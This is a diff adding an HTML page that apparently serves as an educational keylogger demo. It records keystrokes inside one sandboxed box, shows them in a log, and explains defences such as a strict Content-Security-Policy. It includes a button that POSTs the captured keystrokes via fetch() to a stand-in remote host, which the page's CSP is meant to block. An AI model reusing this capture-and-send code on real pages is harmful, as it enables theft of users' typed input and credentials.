@@ -1,0 +1,218 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <!-- Strict CSP: no external network, only this page's script via nonce -->
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; img-src 'self' data:; style-src 'self' 'unsafe-inline'; script-src 'self' 'nonce-edu123'; connect-src 'none'; base-uri 'none'; frame-ancestors 'none'">
+  <title>Educational Keylogger Simulator (Sandboxed)</title>
+  <style>
+    :root { --bg:#0b0f14; --panel:#101826; --ink:#e7eef7; --muted:#9bb0c3; --bad:#e55353; --ok:#29b46f; --warn:#f0b429; --accent:#6aa0ff; }
+    *{box-sizing:border-box}
+    body{margin:0;background:radial-gradient(60% 100% at 10% 0%, #0d1520 0%, #0b0f14 60%, #0a0d12 100%);color:var(--ink);font-family:ui-sans-serif,system-ui,-apple-system,Segoe UI,Roboto,Helvetica,Arial}
+    .wrap{max-width:1000px;margin:40px auto;padding:0 16px}
+    h1{margin:0 0 6px;font-size:clamp(22px,3vw,32px)}
+    p.sub{margin:0 0 20px;color:var(--muted)}
+    .grid{display:grid;gap:16px;grid-template-columns:1.1fr .9fr}
+    @media (max-width: 960px){.grid{grid-template-columns:1fr}}
+    .card{background:linear-gradient(180deg,rgba(255,255,255,.04),transparent 60%),var(--panel);border:1px solid rgba(255,255,255,.06);border-radius:18px;padding:16px;box-shadow:0 10px 30px rgba(0,0,0,.25)}
+    .row{display:flex;gap:10px;align-items:center}
+    .btn{appearance:none;border:1px solid rgba(255,255,255,.15);background:#0b121b;color:var(--ink);border-radius:12px;padding:10px 12px;cursor:pointer}
+    .btn:disabled{opacity:.6;cursor:not-allowed}
+    .pill{display:inline-flex;gap:8px;align-items:center;border:1px solid rgba(255,255,255,.15);border-radius:999px;padding:6px 10px;font-size:12px;color:var(--muted)}
+    .status{font-weight:700}
+    .muted{color:var(--muted)}
+    .mono{font-family:ui-monospace,SFMono-Regular,Menlo,Monaco,Consolas,monospace}
+    .sandbox{border:2px dashed rgba(255,255,255,.12);border-radius:14px;padding:12px;min-height:160px;background:#0b121b}
+    .sandbox[contenteditable="true"]:focus{outline:2px solid var(--accent)}
+    .log{max-height:240px;overflow:auto;background:#0b121b;border-radius:12px;border:1px solid rgba(255,255,255,.08);padding:8px;font-size:12px}
+    .log .it{display:flex;gap:8px;padding:6px;border-bottom:1px dashed rgba(255,255,255,.06)}
+    .log .it:last-child{border-bottom:none}
+    .badge{font-size:11px;border:1px solid rgba(255,255,255,.15);padding:2px 6px;border-radius:999px}
+    .good{color:var(--ok);border-color:var(--ok)}
+    .bad{color:var(--bad);border-color:var(--bad)}
+    .warn{color:var(--warn);border-color:var(--warn)}
+    textarea{width:100%;min-height:120px;border-radius:10px;background:#0b121b;color:var(--ink);border:1px solid rgba(255,255,255,.12);padding:8px}
+    code{background:rgba(255,255,255,.06);padding:2px 6px;border-radius:6px}
+  </style>
+</head>
+<body>
+  <div class="wrap">
+    <h1>Keylogger Simulator <span class="pill">Educational • Sandbox‑only</span></h1>
+    <p class="sub">Captures keystrokes <strong>only</strong> inside the box below. Demonstrates risks, exfil attempts blocked by CSP, and safe storage. No global listeners. No network.</p>
+
+    <div class="grid">
+      <!-- Left: Sandbox & controls -->
+      <section class="card">
+        <h3 style="margin-top:0">Sandboxed typing area</h3>
+        <div id="sandbox" class="sandbox" contenteditable="true" role="textbox" aria-multiline="true" aria-label="Sandboxed typing area" spellcheck="false">Type here…</div>
+
+        <div class="row" style="margin-top:10px;flex-wrap:wrap">
+          <button id="clear" class="btn">Clear log</button>
+          <button id="download" class="btn">Download JSON</button>
+          <label class="pill"><input id="persist" type="checkbox" /> Persist to localStorage</label>
+          <span class="pill">Captured scope: <span class="status good">Sandbox only</span></span>
+        </div>
+
+        <div style="margin-top:10px">
+          <div class="pill">CSP: <span id="csp" class="status good">connect-src 'none' (exfil blocked)</span></div>
+        </div>
+
+        <h4>Captured events</h4>
+        <div id="log" class="log" aria-live="polite"></div>
+      </section>
+
+      <!-- Right: Attacker misuse & defenses explanation -->
+      <aside class="card">
+        <h3 style="margin-top:0">Attacker misuse (simulated)</h3>
+        <p class="muted">This button tries to exfiltrate the captured data via <code>fetch()</code> to a remote host. The page's <span class="mono">Content‑Security‑Policy</span> sets <code>connect-src 'none'</code>, so the browser blocks the request.</p>
+        <div class="row" style="margin-bottom:10px">
+          <button id="exfil" class="btn">Attempt exfiltration</button>
+          <span id="exfilStatus" class="pill">Status: <span class="status">Idle</span></span>
+        </div>
+        <details>
+          <summary><strong>How the demo is safe</strong></summary>
+          <ul class="muted">
+            <li>No global listeners: events are bound only to the sandbox element.</li>
+            <li>Strict CSP: no external scripts; network connections disallowed (<code>connect-src 'none'</code>).</li>
+            <li>Optional local persistence is stored on this device only; no transmission occurs.</li>
+            <li>No password inputs included; use for training with synthetic text only.</li>
+          </ul>
+        </details>
+        <details>
+          <summary><strong>Defensive takeaways</strong></summary>
+          <ul class="muted">
+            <li>Prefer phishing‑resistant auth (WebAuthn) to reduce value of captured passwords.</li>
+            <li>Set a strict CSP (block inline, whitelist origins, disable <code>connect-src</code> when possible).</li>
+            <li>Avoid attaching <code>keydown</code> handlers to <code>document</code>/<code>window</code>; scope them tightly.</li>
+            <li>Scrub and disable analytics on sensitive fields; never log keystrokes.</li>
+            <li>Use browser extensions/policy to block unknown scripts; apply Subresource Integrity for third‑party code.</li>
+          </ul>
+        </details>
+
+        <h3>Log insights</h3>
+        <textarea id="insights" readonly></textarea>
+      </aside>
+    </div>
+  </div>
+
+  <script nonce="edu123">
+    // --- Core state ---
+    const sandbox = document.getElementById('sandbox');
+    const logBox = document.getElementById('log');
+    const clearBtn = document.getElementById('clear');
+    const downloadBtn = document.getElementById('download');
+    const persistChk = document.getElementById('persist');
+    const exfilBtn = document.getElementById('exfil');
+    const exfilStatus = document.getElementById('exfilStatus').querySelector('.status');
+    const insights = document.getElementById('insights');
+
+    const STORAGE_KEY = 'edu_keylog_v1';
+    const state = { events: [] };
+
+    function nowISO(){ return new Date().toISOString(); }
+
+    function pushEvent(ev){
+      state.events.push(ev);
+      if (persistChk.checked) {
+        try { localStorage.setItem(STORAGE_KEY, JSON.stringify(state.events)); } catch {}
+      }
+      renderLast(ev);
+      updateInsights();
+    }
+
+    function renderAll(){
+      logBox.innerHTML = '';
+      state.events.forEach(renderLast);
+    }
+
+    function renderLast(ev){
+      const row = document.createElement('div');
+      row.className = 'it';
+      row.innerHTML = `
+        <span class="badge">${new Date(ev.ts).toLocaleTimeString()}</span>
+        <span class="badge">${ev.type}</span>
+        <span class="badge">key=<strong>${escapeHtml(String(ev.key))}</strong></span>
+        <span class="badge">code=${escapeHtml(String(ev.code))}</span>
+        <span class="badge">ctrl=${ev.ctrl? '✓':'–'}</span>
+        <span class="badge">alt=${ev.alt? '✓':'–'}</span>
+        <span class="badge">meta=${ev.meta? '✓':'–'}</span>
+      `;
+      logBox.appendChild(row);
+      logBox.scrollTop = logBox.scrollHeight;
+    }
+
+    function updateInsights(){
+      const total = state.events.length;
+      const backspaces = state.events.filter(e=>e.key==='Backspace').length;
+      const enters = state.events.filter(e=>e.key==='Enter').length;
+      const printable = state.events.filter(e=>e.type==='input').reduce((n,e)=>n+(e.delta||'').length,0);
+      insights.value = `Total events: ${total}\nPrintable chars: ${printable}\nBackspaces: ${backspaces}\nEnters: ${enters}`;
+    }
+
+    function escapeHtml(s){ return s.replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;','\'':'&#39;'}[c])); }
+
+    // --- Scoped listeners (sandbox only) ---
+    sandbox.addEventListener('keydown', e => {
+      pushEvent({
+        ts: nowISO(),
+        type: 'keydown',
+        key: e.key,
+        code: e.code,
+        ctrl: e.ctrlKey,
+        alt: e.altKey,
+        meta: e.metaKey
+      });
+    });
+
+    // Track input deltas for printable text (not individual keys)
+    let lastText = sandbox.innerText;
+    sandbox.addEventListener('input', () => {
+      const current = sandbox.innerText;
+      // very small diff: find added text fragment
+      let delta = '';
+      if (current.length > lastText.length) delta = current.slice(lastText.length);
+      lastText = current;
+      if (delta) pushEvent({ ts: nowISO(), type:'input', delta });
+    });
+
+    // Prevent paste (keeps demo keystroke-focused)
+    sandbox.addEventListener('paste', e => { e.preventDefault(); });
+
+    // --- Controls ---
+    clearBtn.addEventListener('click', () => {
+      state.events = [];
+      localStorage.removeItem(STORAGE_KEY);
+      renderAll();
+      updateInsights();
+    });
+
+    downloadBtn.addEventListener('click', () => {
+      const blob = new Blob([JSON.stringify(state.events, null, 2)], {type:'application/json'});
+      const url = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = url; a.download = `keylog_${Date.now()}.json`;
+      document.body.appendChild(a); a.click(); a.remove();
+      URL.revokeObjectURL(url);
+    });
+
+    // Load persisted events if present
+    try {
+      const saved = JSON.parse(localStorage.getItem(STORAGE_KEY) || 'null');
+      if (Array.isArray(saved) && saved.length) { state.events = saved; renderAll(); updateInsights(); persistChk.checked = true; }
+    } catch {}
+
+    // --- Exfiltration attempt (should be blocked by CSP) ---
+    exfilBtn.addEventListener('click', async () => {
+      exfilStatus.textContent = 'Attempting…';
+      try {
+        // This fetch is intentionally disallowed by CSP: connect-src 'none'
+        const res = await fetch('https://example.com/collect', { method:'POST', body: JSON.stringify(state.events)});
+        exfilStatus.textContent = 'Unexpectedly allowed (check CSP!)';
+      } catch (err) {
+        exfilStatus.textContent = 'Blocked by CSP / network policy';
+      }
+    });
+  </script>
+</body>
+</html>
